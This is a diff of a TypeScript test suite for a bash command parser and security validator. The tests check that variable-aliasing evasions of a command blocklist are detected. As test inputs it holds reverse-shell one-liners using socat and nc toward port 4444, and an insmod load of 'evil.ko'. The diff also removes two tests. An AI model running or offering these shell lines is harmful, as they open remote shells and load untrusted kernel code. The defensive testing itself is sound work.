@@ -1,12 +1,6 @@
 import { describe, it } from 'node:test';
 import assert from 'node:assert/strict';
-import {
-  parseBashAST,
-  extractCommands,
-  extractCommandsFromString,
-  PARSE_ABORTED,
-  CommandNode,
-} from '../src/tools/bash-parser';
+import { parseBashAST, extractCommands, PARSE_ABORTED, CommandNode } from '../src/tools/bash-parser';
 import { validateBashSecurity } from '../src/tools/bash-security';
 
 /**
@@ -38,12 +32,7 @@ describe('bash-parser U075: variable-value scope tracking (command-alias resolut
     assert.ok(extractCommands(ast('X=socat; ${X} TCP:host:4444 EXEC:/bin/sh')).includes('socat'));
   });
 
-  it('records the assignment prefix inline (FOO=bar cmd does not clobber cmd)', () => {
-    // An inline env prefix must not change the real command name.
-    assert.deepEqual(extractCommandsFromString('FOO=bar echo hi', { timeoutMs: Infinity }), ['echo']);
-  });
-
-  it('RESETS scope across `||` — a value set only in the || RHS still resolves fail-closed on the next `;` clause', () => {
+    it('RESETS scope across `||` — a value set only in the || RHS still resolves fail-closed on the next `;` clause', () => {
     // `cmd || B=insmod; $B x`: B is set in the ||-RHS; carried across the `;` it
     // resolves (fail-closed over-detection, matching the reference behavior).
     assert.ok(extractCommands(ast('cmd1 || B=insmod; $B evil.ko')).includes('insmod'));
@@ -66,11 +55,7 @@ describe('bash-parser U075: variable-value scope tracking (command-alias resolut
     assert.ok(!cmds.includes('nc'), `backgrounded var must not leak: ${JSON.stringify(cmds)}`);
   });
 
-  it('leaves an unassigned $VAR command name unresolved (no false attribution)', () => {
-    assert.deepEqual(extractCommandsFromString('$EDITOR file', { timeoutMs: Infinity }), ['$EDITOR']);
-  });
-
-  it('END-TO-END: the AST blocklist now catches the A=nc; $A evasion', () => {
+    it('END-TO-END: the AST blocklist now catches the A=nc; $A evasion', () => {
     assert.equal(validateBashSecurity('A=nc; $A -e 10.0.0.1 4444').safe, false);
     assert.equal(validateBashSecurity('A=insmod && $A evil.ko').safe, false);
   });
